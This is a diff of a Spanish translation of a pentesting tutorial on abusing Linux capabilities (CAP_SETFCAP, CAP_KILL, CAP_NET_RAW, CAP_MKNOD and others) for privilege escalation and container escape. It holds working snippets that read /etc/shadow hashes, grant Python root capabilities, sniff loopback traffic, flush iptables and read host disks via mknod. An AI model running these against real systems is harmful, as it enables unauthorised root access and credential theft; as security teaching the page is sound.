-3. Leer un hash objetivo y hacer crack/pivot.
+1. Cambia el EGID a `shadow` (u otro grupo con privilegios).
+2. Usa `chown` en `/etc/shadow` para establecer tu UID conservando el grupo `shadow`.
+3. Lee un hash objetivo y descífralo o úsalo para pivotar.
 
 ```python
 import os
@@ -1294,17 +1294,17 @@ os.chown("/etc/shadow", LAB_UID, SHADOW_GID)
 os.system("grep '^root:' /etc/shadow > /tmp/root.hash")
 ```
 
-Esto evita necesitar acceso directo como root y suele ser suficiente para pivotar mediante la reutilización de credenciales.
+Así se evita necesitar acceso root completo directamente y, por lo general, basta para pivotar mediante la reutilización de credenciales.
 
-Si **docker** está instalado, podrías **suplantar** al **grupo docker** y abusar de él para comunicarte con el [**socket de docker** y escalar privilegios](#writable-docker-socket).
+Si **docker** está instalado, podrías **suplantar la identidad** del **grupo docker** y abusar de ello para comunicarte con el [**socket de Docker** y escalar privilegios](#writable-docker-socket).
 
 ## CAP_SETFCAP
 
-**Esta capability permite que un proceso establezca file capabilities**.<sup>[[14]](#references)</sup>
+**Esta capacidad permite que un proceso establezca capacidades de archivo**.<sup>[[14]](#references)</sup>
 
-**Ejemplo con un binario**
+**Ejemplo con binario**
 
-Si Python tiene esta **capability**, puedes abusar de ella muy fácilmente para escalar privilegios a root:
+Si Python tiene esta **capacidad**, puedes abusar de ella muy fácilmente para escalar privilegios a root:
 
 ```python:setcapability.py
 import ctypes, sys
@@ -1334,14 +1334,14 @@ python setcapability.py /usr/bin/python2.7
 ```
 
 > [!WARNING]
-> Un conjunto de capabilities escrito recientemente reemplaza al conjunto anterior; si luego se ejecuta el helper solo con las nuevas capabilities, puede que ya no conserve `CAP_SETFCAP` para actualizar otro archivo.<sup>[[14]](#references)[[25]](#references)</sup>
+> Un conjunto de capacidades de archivo recién escrito reemplaza al conjunto anterior; si después se ejecuta el helper solo con las nuevas capacidades, es posible que ya no conserve `CAP_SETFCAP` para actualizar otro archivo.<sup>[[14]](#references)[[25]](#references)</sup>
 
-Una vez que tengas [SETUID capability](linux-capabilities.md#cap_setuid), puedes ir a su sección para ver cómo escalar privilegios.
+Una vez que tengas la [capacidad SETUID](linux-capabilities.md#cap_setuid), puedes ir a su sección para ver cómo escalar privilegios.
 
-**Ejemplo con entorno (Docker breakout)**
+**Ejemplo con entorno (escape de Docker)**
 
-El conjunto predeterminado de capabilities documentado de Docker incluye **CAP_SETFCAP**, pero el conjunto real depende de la configuración del runtime.<sup>[[19]](#references)</sup>
-Puedes inspeccionar las capabilities del proceso con:
+El conjunto de capacidades predeterminado documentado de Docker incluye **CAP_SETFCAP**, pero el conjunto real depende de la configuración del entorno de ejecución.<sup>[[19]](#references)</sup>
+Puedes inspeccionar las capacidades del proceso con:
 
 ```bash
 cat /proc/`pidof bash`/status | grep Cap
@@ -1355,7 +1355,7 @@ capsh --decode=00000000a80425fb
 0x00000000a80425fb=cap_chown,cap_dac_override,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_net_bind_service,cap_net_raw,cap_sys_chroot,cap_mknod,cap_audit_write,cap_setfcap
 ```
 
-Esta capability permite escribir capabilities de archivo, pero por sí sola no concede esas capabilities al proceso actual ni elude las reglas de archivo, conjunto de límites y espacio de nombres que se aplican al ejecutar el archivo.<sup>[[14]](#references)</sup>
+Esta capacidad permite escribir capacidades de archivo, pero por sí sola no concede esas capacidades al proceso actual ni elude las reglas del archivo, del conjunto de límites de capacidades y del espacio de nombres que se aplican al ejecutar el archivo.<sup>[[14]](#references)</sup>
 
 ```bash
 getcap /usr/bin/gdb
@@ -1367,15 +1367,15 @@ setcap cap_sys_admin,cap_sys_ptrace+eip /usr/bin/gdb
 bash: /usr/bin/gdb: Operation not permitted
 ```
 
-Las capabilities permitidas del archivo están limitadas por el conjunto de capabilities de límite del proceso, y el bit effective del archivo controla si el conjunto permitido del archivo se añade al conjunto effective del proceso. Por eso, añadir capabilities a un archivo no hace que todas las capabilities solicitadas puedan usarse automáticamente al ejecutarlo.<sup>[[14]](#references)</sup>
+Las capacidades permitidas del archivo están limitadas por el conjunto de límites de capacidades del proceso, y el bit effective del archivo controla si el conjunto permitido del archivo se añade al conjunto efectivo del proceso. Por eso, añadir capacidades a un archivo no hace que automáticamente todas las capacidades solicitadas puedan usarse en tiempo de ejecución.<sup>[[14]](#references)</sup>
 
 ## CAP_SYS_RAWIO
 
-[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite realizar varias operaciones sensibles, como acceder a `/dev/mem`, `/dev/kmem` o `/proc/kcore`, modificar `mmap_min_addr`, acceder a las llamadas al sistema `ioperm(2)` e `iopl(2)`, y ejecutar varios comandos de disco. Esta capability también habilita `FIBMAP ioctl(2)`, lo que ha causado problemas en el [pasado](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html). Según la página de manual, también permite a quien la posee realizar diversas operaciones específicas de dispositivos en otros dispositivos.<sup>[[14]](#references)</sup>
+[**CAP_SYS_RAWIO**](https://man7.org/linux/man-pages/man7/capabilities.7.html) proporciona varias operaciones sensibles, incluido el acceso a `/dev/mem`, `/dev/kmem` o `/proc/kcore`, y la modificación de `mmap_min_addr`, el acceso a las llamadas al sistema `ioperm(2)` e `iopl(2)`, y varios comandos de disco. El `FIBMAP ioctl(2)` también está habilitado mediante esta capacidad, lo que ha causado problemas en el [pasado](http://lkml.iu.edu/hypermail/linux/kernel/9907.0/0132.html). Según la página del manual, esto también permite a quien la posee realizar una serie de operaciones específicas del dispositivo en otros dispositivos.<sup>[[14]](#references)</sup>
 
-Esto puede ser útil para **privilege escalation** y **Docker breakout**.<sup>[[14]](#references)</sup>
+Esto puede ser útil para la **escalada de privilegios** y la **salida de un contenedor Docker**.<sup>[[14]](#references)</sup>
 
-La capability por sí sola no expone una interfaz útil. Un container breakout también requiere un dispositivo o recurso del host accesible, permisos de device-cgroup y del sistema de archivos, y una técnica específica del hardware y del kernel. Las restricciones estrictas de `/dev/mem`, el kernel lockdown, la virtualización, seccomp y las políticas LSM suelen eliminar las vías genéricas. Primero, verifica la capability y la exposición:
+La capacidad por sí sola no expone una interfaz útil. Para escapar de un contenedor también se necesita un dispositivo o recurso del host accesible, permisos del cgroup de dispositivos y del sistema de archivos, y una técnica específica del hardware y del kernel. Las políticas estrictas para `/dev/mem`, el bloqueo del kernel, la virtualización, seccomp y LSM suelen eliminar las vías genéricas. Valida primero la capacidad y la exposición:
 
 ```bash
 capsh --print | grep cap_sys_rawio
@@ -1383,7 +1383,7 @@ ls -l /dev/mem /dev/port 2>/dev/null
 find /sys/bus/pci/devices -maxdepth 2 -name 'resource*' -ls 2>/dev/null
 ```
 
-Si `/dev/mem` es la interfaz autorizada, un laboratorio de pruebas desechable puede demostrar la divulgación de memoria de nodo entre límites al leer y calcular el hash de un rango seleccionado del mapa de hardware de ese laboratorio:
+Si `/dev/mem` es la interfaz aprobada, un laboratorio desechable puede demostrar la divulgación de memoria de nodo entre límites leyendo y calculando el hash de un rango seleccionado a partir del mapa de hardware de ese laboratorio:
 
 ```bash
 approved_physical_address=<lab-provided-decimal-address>
@@ -1395,15 +1395,15 @@ sha256sum /tmp/ht-rawio-proof.bin
 rm /tmp/ht-rawio-proof.bin
 ```
 
-No adivines el rango: leer algunas regiones MMIO puede tener efectos secundarios, y una dirección válida en una plataforma puede controlar hardware o memoria del kernel en otra. Modificar la memoria del kernel o controlar dispositivos requiere una prueba aprobada y específica de la plataforma; no existe un ejemplo universal seguro de escritura directa.
+No adivines el rango: la lectura de algunas regiones MMIO puede tener efectos secundarios, y una dirección válida en una plataforma puede controlar hardware o memoria del kernel en otra. La modificación de memoria del kernel o el control de dispositivos requieren una prueba aprobada y específica de la plataforma; no existe un ejemplo universal seguro de escritura directa.
 
 ## CAP_KILL
 
-**Esta capability omite las comprobaciones de permisos para enviar señales a procesos en los casos definidos por el kernel**.<sup>[[14]](#references)</sup>
+**Esta capacidad omite las comprobaciones de permisos para enviar señales a procesos en los casos definidos por el kernel**.<sup>[[14]](#references)</sup>
 
-**Ejemplo con binario**
+**Ejemplo con un binario**
 
-Supongamos que el binario **`python`** tiene esta capability. Si además pudieras **modificar algún servicio o la configuración de un socket** (o cualquier archivo de configuración relacionado con un servicio), podrías instalarle un backdoor, matar el proceso relacionado con ese servicio y esperar a que se ejecute el nuevo archivo de configuración con tu backdoor.
+Supongamos que el binario **`python`** tiene esta capacidad. Si también pudieras **modificar algún servicio o la configuración de un socket** (o cualquier archivo de configuración relacionado con un servicio), podrías introducir una puerta trasera, y luego matar el proceso relacionado con ese servicio y esperar a que se ejecute el nuevo archivo de configuración con tu puerta trasera.
 
 ```python
 #Use this python code to kill arbitrary processes
@@ -1413,9 +1413,9 @@ pgid = os.getpgid(341)
 os.killpg(pgid, signal.SIGKILL)
 ```
 
-**Privesc con kill**
+**Escalada de privilegios con kill**
 
-Si tienes capacidades de kill y hay un **programa de Node ejecutándose como root** (o como otro usuario), probablemente podrías **enviarle** la **señal SIGUSR1** y hacer que **abra el depurador de Node**, al que puedes conectarte.
+Si tienes capacidades de kill y hay un **programa de Node en ejecución como root** (o como otro usuario), probablemente podrías **enviarle** la **señal SIGUSR1** y hacer que **abra el depurador de Node** , al que podrías conectarte.
 
 ```bash
 kill -s SIGUSR1 <nodejs-ps>
@@ -1430,11 +1430,11 @@ kill -s SIGUSR1 <nodejs-ps>
 
 ## CAP_NET_BIND_SERVICE
 
-**Esta capability permite enlazarse a puertos de Internet inferiores a 1024.** No otorga directamente privilegios más amplios para la escalada de privilegios.<sup>[[14]](#references)</sup>
+**Esta capacidad permite enlazarse a puertos de Internet inferiores a 1024.** No otorga directamente mayores privilegios para la escalada.<sup>[[14]](#references)</sup>
 
 **Ejemplo con un binario**
 
-Si **`python`** tiene esta capability, podrá escuchar en cualquier puerto e incluso conectarse desde ese puerto a cualquier otro (algunos servicios requieren conexiones desde puertos privilegiados).
+Si **`python`** tiene esta capacidad, podrá escuchar en cualquier puerto e incluso conectarse desde él a cualquier otro puerto (algunos servicios requieren conexiones desde puertos con privilegios específicos).
 
 {{#tabs}}
 {{#tab name="Listen"}}
@@ -1466,28 +1466,28 @@ s.connect(('10.10.10.10',500))
 
 ## CAP_NET_RAW
 
-[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite a los procesos **crear sockets RAW y PACKET**, lo que les permite generar y enviar paquetes de red arbitrarios. Esto puede provocar riesgos de seguridad en entornos contenerizados, como spoofing de paquetes, inyección de tráfico y elusión de controles de acceso a la red. Los actores maliciosos podrían aprovecharlo para interferir con el enrutamiento de contenedores o comprometer la seguridad de la red del host, especialmente sin protecciones de firewall adecuadas. Además, **CAP_NET_RAW** permite operaciones como hacer ping mediante solicitudes ICMP RAW.<sup>[[14]](#references)</sup>
+[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite a los procesos **crear sockets RAW y PACKET**, lo que les permite generar y enviar paquetes de red arbitrarios. Esto puede generar riesgos de seguridad en entornos con contenedores, como la suplantación de paquetes, la inyección de tráfico y la elusión de controles de acceso a la red. Los actores maliciosos podrían aprovechar esto para interferir con el enrutamiento de los contenedores o comprometer la seguridad de la red del host, especialmente si no hay protecciones adecuadas de cortafuegos. Además, **CAP_NET_RAW** permite operaciones como hacer ping mediante solicitudes ICMP RAW.<sup>[[14]](#references)</sup>
 
-**Esto puede permitir la captura de paquetes con una interfaz de socket adecuada.** No concede directamente una escalada de privilegios más amplia.<sup>[[14]](#references)</sup>
+**Esto puede permitir capturar paquetes mediante una interfaz de socket adecuada.** No otorga directamente mayores privilegios para la escalada.<sup>[[14]](#references)</sup>
 
-Para una vía de exposición de credenciales, confirma también que la cuenta actual pueda ejecutar una herramienta de captura con capabilities efectivas, que el tráfico pertinente pase por una interfaz visible en su namespace de red y que el material de autenticación se envíe en texto plano. Por ejemplo, las credenciales HTTP Basic en HTTP sin cifrar pueden observarse en loopback si la herramienta de captura puede acceder a esa interfaz. Para cambiar de cuenta, además, es necesario que la credencial capturada funcione para otra identidad; una file capability o una solicitud de inicio de sesión visible no demuestra por sí sola que se reutilice la contraseña.
+Para que exista una vía de exposición de credenciales, confirma también que la cuenta actual pueda ejecutar una herramienta de captura con capacidades efectivas, que el tráfico pertinente atraviese una interfaz visible en su espacio de nombres de red y que las credenciales de autenticación se envíen en texto sin cifrar. Por ejemplo, las credenciales HTTP Basic transmitidas por HTTP sin cifrar pueden observarse en loopback si la herramienta de captura puede acceder a esa interfaz. El cambio de identidad requiere además que la credencial capturada funcione para otra identidad; una capacidad de archivo o una solicitud de inicio de sesión visible no demuestra por sí sola la reutilización de una contraseña.
 
-En un host inalámbrico, una herramienta ejecutable de auditoría de WPS, como `reaver`, con `CAP_NET_RAW` efectiva, junto con un AP y una interfaz en modo monitor visibles mediante `iw dev`, es otra señal que conviene revisar. **No** demuestra que exista una escalada viable: el AP debe permitir la autenticación WPS mediante PIN sin un bloqueo efectivo, ser accesible desde la interfaz inalámbrica y revelar una PSK; los privilegios del host solo cambian si esa PSK se reutiliza para una cuenta. La enumeración pasiva debe indicar los modos y las capabilities de la interfaz, no transmitir sondas ni probar PIN. Consulta [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755) para conocer la debilidad del PIN de WPS y la [documentación del proyecto Reaver](https://github.com/shift/reaver-wps) para conocer el comportamiento de la herramienta.
+En un equipo host inalámbrico, una herramienta ejecutable de auditoría de WPS como `reaver` con `CAP_NET_RAW` efectivo, junto con un punto de acceso y una interfaz en modo monitor visibles mediante `iw dev`, constituye otra pista para la revisión. **No** es prueba de que pueda realizarse una escalada de privilegios: el punto de acceso debe permitir la autenticación WPS con PIN sin un bloqueo efectivo, ser accesible desde la interfaz inalámbrica y revelar una PSK; los privilegios del host solo cambian si esa PSK se reutiliza para una cuenta. La enumeración pasiva debe informar de los modos y las capacidades de la interfaz, no transmitir sondeos ni probar PIN. Consulta [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755) para conocer la vulnerabilidad del PIN de WPS y [la documentación del proyecto Reaver](https://github.com/shift/reaver-wps) para conocer el comportamiento de la herramienta.
 
 **Ejemplo con un binario**
 
-Si el binario **`tcpdump`** tiene esta capability, podrás usarlo para capturar información de red.
+Si el binario **`tcpdump`** tiene esta capacidad, podrás usarlo para capturar información de la red.
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/sbin/tcpdump = cap_net_raw+ep
 ```
 
-Si el **entorno** concede esta capacidad, **`tcpdump`** también puede usarla para sniffear tráfico.<sup>[[14]](#references)</sup>
+Si el **entorno** concede esta capacidad, **`tcpdump`** también puede usarla para detectar el tráfico.<sup>[[14]](#references)</sup>
 
-**Ejemplo con binario 2**
+**Ejemplo con un binario 2**
 
-El siguiente ejemplo es código de **`python2`** que puede ser útil para interceptar el tráfico de la interfaz "**lo**" (**localhost**). El código es del laboratorio "_The Basics: CAP-NET_BIND + NET_RAW_" de [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com).<sup>[[1]](#references)</sup>
+El siguiente ejemplo es código de **`python2`** que puede ser útil para interceptar el tráfico de la interfaz «**lo**» (**localhost**). El código procede del laboratorio «_Lo básico: CAP-NET_BIND + NET_RAW_» de [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com).<sup>[[1]](#references)</sup>
 
 ```python
 import socket
@@ -1535,13 +1535,13 @@ while True:
 
 ## CAP_NET_ADMIN + CAP_NET_RAW
 
-[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) otorga a quien la posee la capacidad de **modificar las configuraciones de red**, incluidos los ajustes del firewall, las tablas de enrutamiento, los permisos de los sockets y los ajustes de las interfaces de red en el namespace de red actual. También puede activar el modo promiscuo en una interfaz de ese namespace; esto podría exponer el tráfico que llega a esa interfaz, pero por sí solo no permite capturar tráfico de interfaces arbitrarias en otros namespaces de red.<sup>[[14]](#references)</sup>
+[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) otorga a quien la posee la capacidad de **modificar las configuraciones de red**, incluidos los ajustes del cortafuegos, las tablas de enrutamiento, los permisos de los sockets y la configuración de las interfaces de red en el espacio de nombres de red actual. También puede habilitar el modo promiscuo en una interfaz de ese espacio de nombres; esto puede exponer el tráfico que llega a esa interfaz, pero por sí solo no permite capturar tráfico de interfaces arbitrarias en otros espacios de nombres de red.<sup>[[14]](#references)</sup>
 
-Estas operaciones afectan al **namespace de red actual** del proceso. Para controlar el estado de red del host se requiere `--network=host`, `hostNetwork: true` en Kubernetes o una primitiva independiente para entrar en otro namespace. `CAP_NET_RAW` por sí solo no equivale a una shell genérica en el host, pero ha intervenido en un escape documentado y específico de un protocolo: una cadena histórica de GCE combinó root, el namespace de red del host, `CAP_NET_ADMIN`, `CAP_NET_RAW`, tráfico de metadatos en texto plano y una solicitud del agente de la máquina virtual que podía ser objeto de una race condition para inyectar una clave SSH. Consulta [GCP - Network Docker Escape](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html) para conocer todos los requisitos previos y las advertencias actuales sobre los metadatos mediante HTTPS.
+Estas operaciones afectan al **espacio de nombres de red actual** del proceso. El control del estado de red del host requiere `--network=host`, `hostNetwork: true` de Kubernetes o una primitiva independiente para entrar en el espacio de nombres. `CAP_NET_RAW` por sí sola no proporciona un shell genérico en el host, pero ha participado en una vía de escape documentada y específica del protocolo: una cadena histórica de GCE combinó root, el espacio de nombres de red del host, `CAP_NET_ADMIN`, `CAP_NET_RAW`, tráfico de metadatos en texto plano y una solicitud al agente invitado susceptible a una condición de carrera para inyectar una clave SSH. Consulta [GCP: escape de Docker mediante la red](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html) para conocer todos los requisitos previos y las salvedades sobre los metadatos HTTPS actuales.
 
 **Ejemplo con un binario**
 
-Supongamos que el **binario de python** tiene estas capabilities.
+Supongamos que el **binario de Python** tiene estas capacidades.
 
 ```python
 #Dump iptables filter table rules
@@ -1557,11 +1557,11 @@ iptc.easy.flush_table('filter')
 
 ## CAP_LINUX_IMMUTABLE
 
-**Esta capability permite modificar flags de inode como inmutable y de solo anexado.** No concede directamente privilegios más amplios para la escalada de privilegios.<sup>[[14]](#references)</sup>
+**Esta capacidad permite modificar indicadores de inode, como los de solo lectura y de solo adición.** No concede directamente privilegios más amplios.<sup>[[14]](#references)</sup>
 
-**Ejemplo con binario**
+**Ejemplo con un binario**
 
-Si descubres que un archivo es inmutable y Python tiene esta capability, puedes **eliminar el atributo de inmutable y hacer que el archivo sea modificable:**
+Si descubres que un archivo es inmutable y Python tiene esta capacidad, puedes **eliminar el atributo de inmutabilidad y hacer que el archivo se pueda modificar:**
 
 ```python
 #Check that the file is imutable
@@ -1588,10 +1588,10 @@ with open('/path/to/file.sh', 'a') as f:
     f.write('New content for the file\n')
 ```
 
-Las operaciones `FS_IOC_GETFLAGS` y `FS_IOC_SETFLAGS` leen y actualizan los flags del inode; `FS_IMMUTABLE_FL` es el flag de inmutabilidad que este ejemplo elimina.<sup>[[27]](#references)</sup>
+Las operaciones `FS_IOC_GETFLAGS` y `FS_IOC_SETFLAGS` leen y actualizan los indicadores del inode; `FS_IMMUTABLE_FL` es el indicador de inmutabilidad que se desactiva en este ejemplo.<sup>[[27]](#references)</sup>
 
 > [!TIP]
-> Ten en cuenta que normalmente este atributo de inmutabilidad se establece y se elimina usando:
+> Ten en cuenta que, normalmente, este atributo de inmutabilidad se establece y se elimina con:
 >
 > ```bash
 > sudo chattr +i file.txt
@@ -1600,18 +1600,18 @@ Las operaciones `FS_IOC_GETFLAGS` y `FS_IOC_SETFLAGS` leen y actualizan los flag
 
 ## CAP_SYS_CHROOT
 
-[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite ejecutar la llamada al sistema `chroot(2)`, que puede permitir escapar de un jail `chroot(2)` construido de forma débil mediante técnicas conocidas.<sup>[[11]](#references)[[14]](#references)</sup>
+[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite ejecutar la llamada al sistema `chroot(2)`, que puede permitir escapar de una jaula `chroot(2)` construida de forma deficiente mediante técnicas conocidas.<sup>[[11]](#references)[[14]](#references)</sup>
 
-Esta es una **capability para escapar de un chroot jail, no para escapar por sí sola de un contenedor al host**. No expone el sistema de archivos del host ni evita sus permisos. Si la raíz del host ya está montada o es accesible mediante `/proc/<pid>/root`, `chroot()` simplemente convierte ese árbol existente en la raíz de rutas del proceso. Por separado, cambiar los mount namespaces con `setns(2)` requiere tanto `CAP_SYS_CHROOT` como `CAP_SYS_ADMIN` en el user namespace del proceso que llama, además de `CAP_SYS_ADMIN` en el user namespace propietario del mount namespace de destino.<sup>[[14]](#references)</sup>
+Se trata de una **capacidad para escapar de una jaula chroot, no de un escape autónomo del contenedor al host**. No expone el sistema de archivos del host ni elude sus permisos. Si la raíz del host ya está montada o es accesible a través de `/proc/<pid>/root`, `chroot()` simplemente convierte ese árbol existente en la raíz de rutas del proceso. Por separado, para cambiar los espacios de nombres de montaje con `setns(2)` se requieren tanto `CAP_SYS_CHROOT` como `CAP_SYS_ADMIN` en el espacio de nombres de usuario del proceso que realiza la llamada, además de `CAP_SYS_ADMIN` en el espacio de nombres de usuario propietario del espacio de nombres de montaje de destino.<sup>[[14]](#references)</sup>
 
-- [Cómo escapar de varias soluciones chroot](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf).<sup>[[11]](#references)</sup>
+- [Cómo escapar de distintas soluciones chroot](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf).<sup>[[11]](#references)</sup>
 - [chw00t: herramienta para escapar de chroot](https://github.com/earthquake/chw00t/)
 
 ## CAP_SYS_BOOT
 
-[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite ejecutar la llamada al sistema `reboot(2)` para reiniciar el sistema, incluidos comandos como `LINUX_REBOOT_CMD_RESTART2`; también permite usar `kexec_load(2)` y, desde Linux 3.17 en adelante, `kexec_file_load(2)` para cargar nuevos kernels de crash o kernels de crash firmados, respectivamente.<sup>[[14]](#references)</sup>
+[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite ejecutar la llamada al sistema `reboot(2)` para reiniciar el sistema, incluidos comandos como `LINUX_REBOOT_CMD_RESTART2`; también habilita `kexec_load(2)` y, a partir de Linux 3.17, `kexec_file_load(2)` para cargar, respectivamente, nuevos kernels de emergencia o kernels de emergencia firmados.<sup>[[14]](#references)</sup>
 
-Dentro de un PID namespace privado, una solicitud `reboot()` compatible termina el proceso init de ese namespace en lugar de reiniciar el host. Por tanto, el impacto de reiniciar el host requiere estar en el PID namespace inicial, normalmente mediante el uso compartido de los PID del host. Una apropiación basada en kexec también requiere una imagen compatible, una syscall disponible y políticas permisivas de lockdown y firma. No actives ninguna de estas operaciones en un host compartido solo para validar la capability:
+Dentro de un espacio de nombres PID privado, una solicitud `reboot()` compatible termina el proceso init de ese espacio de nombres en lugar de reiniciar el host. Por lo tanto, para que el impacto incluya el reinicio del host se requiere el espacio de nombres PID inicial, normalmente mediante el uso compartido de los PID del host. Una toma de control mediante kexec requiere, además, una imagen compatible, una llamada al sistema disponible y políticas permisivas de bloqueo y firma. No actives ninguna de estas operaciones en un host compartido solo para validar la capacidad:
 
 ```bash
 capsh --print | grep cap_sys_boot
@@ -1622,30 +1622,30 @@ cat /sys/kernel/security/lockdown 2>/dev/null
 
 ## CAP_SYSLOG
 
-[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html) se separó de **CAP_SYS_ADMIN**, más amplia, en Linux 2.6.37, otorgando específicamente la capacidad de usar la llamada `syslog(2)`. Esta capacidad permite ver direcciones del kernel mediante `/proc` e interfaces similares cuando la configuración `kptr_restrict` está en 1, lo que controla la exposición de direcciones del kernel. Desde Linux 2.6.39, el valor predeterminado de `kptr_restrict` es 0, lo que significa que se exponen las direcciones del kernel, aunque muchas distribuciones lo establecen en 1 (ocultar direcciones excepto al uid 0) o 2 (ocultar siempre las direcciones) por motivos de seguridad.<sup>[[14]](#references)</sup>
+[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html) se separó de **CAP_SYS_ADMIN** , de alcance más amplio, en Linux 2.6.37, otorgando específicamente la capacidad de usar la llamada `syslog(2)`. Esta capacidad permite ver direcciones del kernel mediante `/proc` y otras interfaces similares cuando el ajuste `kptr_restrict` está en 1, lo que controla la exposición de las direcciones del kernel. Desde Linux 2.6.39, el valor predeterminado de `kptr_restrict` es 0, lo que significa que las direcciones del kernel quedan expuestas, aunque muchas distribuciones lo establecen en 1 (oculta las direcciones salvo para uid 0) o en 2 (oculta siempre las direcciones) por motivos de seguridad.<sup>[[14]](#references)</sup>
 
-Además, **CAP_SYSLOG** permite acceder a la salida de `dmesg` cuando `dmesg_restrict` está establecido en 1. A pesar de estos cambios, **CAP_SYS_ADMIN** conserva la capacidad de realizar operaciones `syslog` por precedentes históricos.<sup>[[14]](#references)</sup>
+Además, **CAP_SYSLOG** permite acceder a la salida de `dmesg` cuando `dmesg_restrict` está en 1. A pesar de estos cambios, **CAP_SYS_ADMIN** conserva la capacidad de realizar operaciones `syslog` debido a precedentes históricos.<sup>[[14]](#references)</sup>
 
 ## CAP_MKNOD
 
-[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html) amplía la funcionalidad de la llamada al sistema `mknod` más allá de crear archivos normales, FIFO (tuberías con nombre) o sockets de dominio UNIX. En concreto, permite crear archivos especiales, que incluyen:<sup>[[14]](#references)</sup>
+[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html) amplía la funcionalidad de la llamada al sistema `mknod` más allá de crear archivos normales, FIFO (tuberías con nombre) o sockets de dominio UNIX. En concreto, permite crear archivos especiales, entre ellos:<sup>[[14]](#references)</sup>
 
-- **S_IFCHR**: Archivos especiales de caracteres, que son dispositivos como las terminales.
-- **S_IFBLK**: Archivos especiales de bloques, que son dispositivos como los discos.
+- **S_IFCHR**: archivos especiales de caracteres, como los dispositivos de terminal.
+- **S_IFBLK**: archivos especiales de bloques, como los dispositivos de disco.
 
-Esta capacidad es útil para procesos que necesitan crear archivos de dispositivo, incluidos dispositivos de caracteres o de bloques.<sup>[[14]](#references)</sup>
+Esta capacidad es útil para los procesos que necesitan crear archivos de dispositivo, incluidos los dispositivos de caracteres o de bloques.<sup>[[14]](#references)</sup>
 
-Está incluida en el conjunto predeterminado de capacidades documentado de Docker; comprueba la configuración real del runtime en lugar de asumir que todos los despliegues utilizan los mismos valores predeterminados ([lista de capacidades predeterminadas de Moby](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19)).<sup>[[19]](#references)</sup>
+Está incluida en el conjunto predeterminado de capacidades documentado de Docker; verifica la configuración real del entorno de ejecución en lugar de suponer que todas las implementaciones usan los mismos valores predeterminados ([lista predeterminada de capacidades de Moby](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19)).<sup>[[19]](#references)</sup>
 
-Para escapar de un contenedor, `CAP_MKNOD` puede crear un nodo que sirva de acceso a un dispositivo real del host que falte, pero **no** crea el dispositivo subyacente ni **omite** el cgroup de dispositivos. La cadena completa requiere:
+Para escapar de un contenedor, `CAP_MKNOD` puede crear un identificador faltante para un dispositivo real del host, pero **no** crea el dispositivo subyacente ni **elude** el cgroup de dispositivos. La cadena completa requiere:
 
-1. `CAP_MKNOD` efectiva en el namespace de usuario inicial, porque la creación de dispositivos no está namespaced.
-2. El tipo de bloque o carácter y los números major/minor correctos de un dispositivo real del host.
+1. `CAP_MKNOD` efectiva en el espacio de nombres de usuario inicial, porque la creación de dispositivos no está aislada por espacios de nombres.
+2. El tipo de bloque o carácter y los números mayor/menor correctos para un dispositivo real del host.
 3. Permiso del cgroup de dispositivos para abrir ese dispositivo.
-4. Un lector compatible con el sistema de archivos, o `CAP_SYS_ADMIN` para montar un sistema de archivos de bloques.
+4. Un lector compatible que reconozca el sistema de archivos, o `CAP_SYS_ADMIN` para montar un sistema de archivos de bloque.
 5. Permisos del sistema de archivos y de LSM para crear y usar el nodo.
 
-Para un dispositivo de bloques de laboratorio de la familia ext cuyos números major/minor reales son `252:1`, una validación de solo lectura es:
+Para un dispositivo de bloque de laboratorio de la familia ext cuyos números mayor/menor reales son `252:1`, una validación de solo lectura es:
 
 ```bash
 mknod /dev/ht-node-root b 252 1
@@ -1654,11 +1654,11 @@ debugfs -R 'cat /etc/hostname' /dev/ht-node-root
 rm /dev/ht-node-root
 ```
 
-Sustituye los números por los que indica `/sys/class/block/<device>/dev`. Si la creación del nodo se realiza correctamente, pero al abrirlo se devuelve `Operation not permitted`, el device cgroup sigue bloqueando el acceso. Este es el resultado normal en un contenedor que solo tiene el `CAP_MKNOD` predeterminado de Docker, sin una autorización explícita para el dispositivo.
+Sustituye los números por los que indique `/sys/class/block/<device>/dev`. Si la creación del nodo se realiza correctamente, pero al abrirlo se devuelve `Operation not permitted`, el cgroup de dispositivos sigue bloqueando el acceso. Este es el resultado normal en un contenedor que solo tiene el `CAP_MKNOD` predeterminado de Docker, sin una autorización explícita para el dispositivo.
 
